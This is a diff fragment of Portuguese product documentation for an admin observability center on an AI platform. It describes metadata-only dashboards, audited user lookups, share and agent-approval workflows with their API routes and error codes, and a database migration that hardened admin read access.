+requisição. Uma aba desconhecida ou oculta na URL cai na primeira aba visível.
+
+**Somente metadados.** Os admins veem contagens, tipos, e-mails e datas, nunca o título nem o conteúdo de um chat ou de um artefato. A
+página diz isso sob o título. Em Atividade, Compartilhamentos e Auditoria o banco garante: essas leituras passam por funções
+`SECURITY DEFINER` de colunas fixas que não devolvem nenhuma coluna de conteúdo. Uma exceção deliberada: para decidir sobre um
+pedido de compartilhamento de agente, o admin vê a **definição** da versão exata do agente que está aprovando (grafo e
+configurações), para aprovar o que leu. É só a definição do agente: nunca uma execução, um chat, uma saída ou um artefato.
+
+| Aba | O que mostra | Origem |
+|---|---|---|
+| **Atividade** | Totais do período (usuários ativos, chats, turnos, artefatos criados e editados, imagens, chamadas e erros de ferramentas, chamadas de modelo, tokens, custo estimado, chamadas sem preço), turnos por dia, uma tabela dos 100 primeiros usuários (por custo e depois turnos) e quebras por tipo, modelo, ferramenta e tipo de artefato. O período é de 7, 30 (o padrão) ou 90 dias, ou um intervalo livre de no máximo 90 dias que termina hoje ou antes. | `GET /api/admin/observability/activity?from=&to=` |
+| **Compartilhamentos** | Todo compartilhamento da plataforma: dono, destinatários, tipo do item, versões, acesso, validade, criação, status e última visualização. Filtre por status (`active` por padrão, `expired`, `revoked`, `all`) e pelo e-mail completo do dono. Nenhum título, token ou snapshot é devolvido. | `GET /api/admin/shares?status=&owner=&limit=&cursor=` |
+| **Aprovações de agentes** | A fila de agentes do Studio cujo dono pediu para compartilhá-los com todo o workspace ou toda a conta: aprovar, rejeitar ou revogar. | `GET /api/admin/agent-share-requests` e as rotas de decisão |
+| **Auditoria** | A trilha de auditoria de admin, da mais nova para a mais antiga, filtrada por prefixo de ação (por exemplo `share.`) e por hash do ator. | `GET /api/admin/audit` (§6.8) |
+
+- **A consulta por usuário é auditada.** Em Atividade, abrir um usuário da tabela lê `activity?user=<e-mail exato>`. O servidor grava
+  uma linha `observability.user_view` (o usuário como hash com chave, nunca o e-mail, mais o período) **antes** de ler os dados. Se a
+  gravação da auditoria falhar, a requisição falha e não devolve dados. A página diz "Esta consulta fica registrada na auditoria."
+- **Revogar um compartilhamento.** Em Compartilhamentos, o admin revoga um compartilhamento ativo com `POST /api/admin/shares/:id/revoke`.
+  É obrigatório um **motivo de 1 a 500 caracteres** (depois de aparar os espaços): motivo vazio responde `400 reason_required`, um
+  motivo maior responde `400 reason_too_long`. A revogação, a notificação ao dono e a linha de auditoria `share.revoke`
+  (`{ by: 'admin', reason }`) são gravadas numa só transação, então nenhuma existe sem as outras. Um compartilhamento desconhecido,
+  expirado ou já revogado responde `404 share_not_found`. O dono vê "Um administrador revogou um compartilhamento seu." no sino de
+  notificações (nada é enviado quando o admin revoga um compartilhamento dele mesmo).
+- **Rejeitar ou revogar o compartilhamento de um agente.** Em Aprovações de agentes, rejeitar um pedido e revogar um compartilhamento
+  aprovado também exigem um motivo de 1 a 500 caracteres. Cada decisão grava a linha de auditoria `agent.share.*` e a notificação ao
+  dono no sino, juntas. Aprovar exige o hash que o admin revisou (`409 hash_mismatch` se o agente mudou), e um admin não decide o
+  próprio pedido (`403 own_request`).
+- **Selo de pendências.** O número de pedidos à espera de decisão aparece na aba **Aprovações de agentes** e na entrada da barra
+  lateral (aparece a partir de 1 e mostra `99+` acima de 99). Vem de `pendingAgentRequests` em `GET /api/admin/observability/meta`
+  e é atualizado a cada troca de rota e depois de cada decisão.
+- **Com agentes desligados.** A aba Aprovações de agentes fica oculta, e nenhum selo aparece, se `agent_studio_enabled` ou
+  `agent_broad_share_enabled` estiver explicitamente `false` nas configurações do app, ou se as tabelas de agentes não existirem. As
+  outras abas não mudam, e o `meta` informa `agentApprovals: false` com `pendingAgentRequests: null`.
+- **Erros.** Um período inválido ou maior que 90 dias responde `400 bad_period`, um e-mail malformado `400 invalid_user`, e uma
+  consulta que passa do limite de 10 s do banco `503 activity_timeout` (a página pede um período menor). Toda resposta das rotas
+  `observability` e `shares` leva `Cache-Control: private, no-store`: sucessos, erros das rotas e as recusas de admin (401, 403, 404).
+  A recusa global de CSRF (403) e a de JSON malformado (400) do app acontecem antes dessas rotas e não carregam dados, então não há
+  nada a guardar em cache.
+
+**O endurecimento das leituras de admin (migração 0046, "O1").** Antes da 2.0.0 duas políticas de segurança por linha deixavam só a
+flag de admin ler todo o `admin_audit` (0007) e todo o `usage_ledger` (0010). Essa flag é uma configuração por transação que o próprio
+app grava, então uma flag forjada lia todas as linhas. As duas políticas deixaram de existir. As leituras de admin agora usam quatro
+funções `SECURITY DEFINER` (`aip_admin_list_audit`, `aip_admin_audit_count`, `aip_admin_bootstrap_seen`, `aip_admin_ledger_rollup`)
+sobre uma política, `aipo_definer_read`, que só vale dentro dessas funções. Cada função exige a flag, e todas menos a verificação do
+boot exigem também uma identidade de usuário, senão não devolvem nada; nenhuma devolve coluna de conteúdo. A migração é idempotente e
+tem `down`; volte o código antes de rodar o `down`, porque a versão anterior lê as tabelas cruas (§6.4).
+
+**Os agendamentos não estão na central.** Não há aba Agendamentos na 2.0.0. O espaço existe no código, mas fica oculto por uma flag de
+build, e um link para `#/observability/schedules` cai na primeira aba visível. Uma visão de todos os agendamentos com custo médio por
+execução, frequência, data do último acesso e **pausa** pelo admin **não foi entregue**: vem na 2.x. Hoje os agendamentos são geridos em
+outros lugares:
+
+- Cada dono gere os próprios agentes agendados em `#/schedules` (**Agentes agendados** na barra lateral e na aba Agentes), onde liga ou
+  desliga um agendamento e lê o histórico de execuções (veja [agents.md](../agents.md#scheduled-agents)).
+- Os admins aprovam, rejeitam ou revogam um agente agendado, e definem o teto de custo, com `GET /api/admin/agents`, suas rotas
+  `approve`, `reject` e `revoke` e `PUT /api/admin/agents/settings` (§6.15).
+
+Do que o pedido trazia, os compartilhamentos são a parte que a central lista e também permite agir hoje: o admin pode cancelar um
+compartilhamento ali.
 
 ---
 
